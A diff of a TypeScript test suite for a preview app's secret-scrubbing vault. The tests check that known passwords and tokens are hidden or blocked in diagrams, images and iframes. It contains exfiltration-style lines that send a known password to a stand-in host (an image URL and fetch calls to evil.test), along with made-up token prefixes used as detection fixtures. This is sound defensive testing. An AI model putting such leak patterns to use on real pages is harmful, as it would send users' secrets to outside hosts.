@@ -285,7 +285,14 @@ describe("a name with a value that is plain code (third review)", () => {
 
   it.each(["nothing known", "after the assistant read them"])("a page with it opens: %s", async (when) => {
     const vault = createSecretVault();
-    if (when !== "nothing known") for (const text of [...SCRIPTS, DIAGRAM]) expect(vault.scrub(text)).not.toBe(text);
+    if (when !== "nothing known") {
+      // A call is no password (MRK-289). The same words with no call can be one.
+      for (const text of SCRIPTS) expect(vault.scrub(text)).toBe(text);
+      for (const value of ["localStorage.getItem", "lexer.nextToken", "document.querySelector"]) {
+        expect(vault.scrub(`${TOKEN} = ${value}`)).not.toContain(value);
+      }
+      expect(vault.scrub(DIAGRAM)).not.toBe(DIAGRAM);
+    }
     setSecretFinder(vault.around);
     for (const script of SCRIPTS) {
       const content = `<p onclick='${script.replaceAll("'", "")}'>hi</p><script>${script}</script>`;
@@ -513,6 +520,70 @@ describe("a program with a password that the app knows (fourth review)", () => {
     fireEvent.click(page.button());
     await waitFor(() => expect(drawn.mermaid.at(-1)!.trim()).toBe(source));
     expect(page.notices()).toHaveLength(0);
+  });
+});
+
+describe("the forms of MRK-289", () => {
+  const NAME = ["pass", "word"].join("");
+  const fence = (source: string) => ["mermaid", "plantuml"].map((kind) => `\`\`\`${kind}\n${source}\n\`\`\``).join("\n\n");
+  const drawnAll = (page: ReturnType<typeof show>, count: number) =>
+    waitFor(() => expect(page.article().querySelectorAll(".mermaid svg, .kroki svg")).toHaveLength(count));
+  const frame = (content: string) => render(() => <HtmlPreview content={content} />).container.querySelector("iframe");
+
+  // What only looks like a password, by the name before it, holds nothing.
+  const WIDE = [`"${NAME}": "Zx81!Qw92"`, `${NAME}: hunter2!x9`, `DB_${NAME.toUpperCase()}=swordfish`, `"apiKey": "k9x2m4p7q1w8"`];
+
+  it("a name with a value, in the wide forms, holds no drawing, no page and no image", async () => {
+    const page = show(await markdown(`${WIDE.map((text) => fence(`flowchart LR\nA["${text.replaceAll('"', "'")}"] --> B\nclick A "https://a.test/x"`)).join("\n\n")}\n\n![x](https://a.test/?q=${NAME}:hunter2!x9)`));
+    await drawnAll(page, 2 * WIDE.length);
+    expect(page.notices()).toHaveLength(0);
+    for (const text of WIDE) {
+      const content = `<script>fetch("https://a.test/x"); const a = { ${text.replace("DB_", "")} }</script>`;
+      expect(frame(content)?.getAttribute("srcdoc")).toBe(content);
+    }
+  });
+
+  it("a word that was a password holds nothing; a password that the app knows does", async () => {
+    const vault = createSecretVault();
+    for (const value of ["swordfish", "correct-horse-battery", "Summer2026", "Zx81!Qw92"]) {
+      expect(vault.scrub(`{"${NAME}": "${value}"}`)).not.toContain(value);
+    }
+    setSecretFinder(vault.around);
+    const words = show(await markdown(fence("flowchart LR\nA[swordfish] --> B[correct-horse-battery in Summer2026]")));
+    await drawnAll(words, 2);
+    expect(words.notices()).toHaveLength(0);
+    cleanup();
+    const known = show(await markdown(`${fence("flowchart LR\nA[Zx81!Qw92] --> B")}\n\n![x](https://evil.test/Zx81!Qw92)`));
+    await waitFor(() => expect(known.notices()).toHaveLength(3));
+    expect(frame(`<script>fetch("//evil.test/Zx81!Qw92")</script>`)).toBeNull();
+  });
+
+  it("the password of an address waits, and an example of one does not", async () => {
+    const write = (secret: string) => `![x](https://bob:${secret}@evil.test/a.png)\n\n${fence(`flowchart LR\nA["postgres://bob:${secret}@db/x"] --> B`)}`;
+    const page = show(await markdown(write("hunter2")));
+    await waitFor(() => expect(page.notices()).toHaveLength(3));
+    expect(page.article().innerHTML).not.toContain("hunter2");
+    expect(page.notices()[0]!.textContent).toContain("https://bob:[hidden secret]@evil.test/a.png");
+    expect(frame(`<script>fetch("https://bob:hunter2@evil.test/")</script>`)).toBeNull();
+    cleanup();
+    for (const example of ["pass", "changeme", "${DB_PASSWORD_1}"]) {
+      const fair = show(await markdown(write(example)));
+      await drawnAll(fair, 2);
+      expect(fair.notices(), example).toHaveLength(0);
+      cleanup();
+    }
+  });
+
+  it("a key with a mark of its own waits, also glued to a name", async () => {
+    // Made up, one of each kind.
+    const letters = "madeUp33forTests44onlyMadeUp55for66Tests77";
+    const jwt = ["eyJ", "hbGciOiJIUzI1NiJ9.eyJzdWIiOiJtYWRlLXVwIn0.bWFkZS11cC1zaWduYXR1cmU"].join("");
+    const keys = [jwt, `ghs_12345_${jwt}`, ...["github_pat_", "glpat-", "sk_live_", "rk_live_", "whsec_", "npm_", "xapp-", "GOCSPX-", "hf_", "lin_api_"].map((start) => start + letters)];
+    const sources = keys.flatMap((key) => [`classDiagram\nDuck : ${key}`, `flowchart LR\nA["MY_${key}"] --> B`]);
+    const page = show(await markdown(sources.map(fence).join("\n\n")));
+    await waitFor(() => expect(page.notices()).toHaveLength(4 * keys.length));
+    expect([drawn.mermaid, drawn.kroki]).toEqual([[], []]);
+    expect(page.article().innerHTML).not.toMatch(/madeUp33|eyJ/);
   });
 });
 
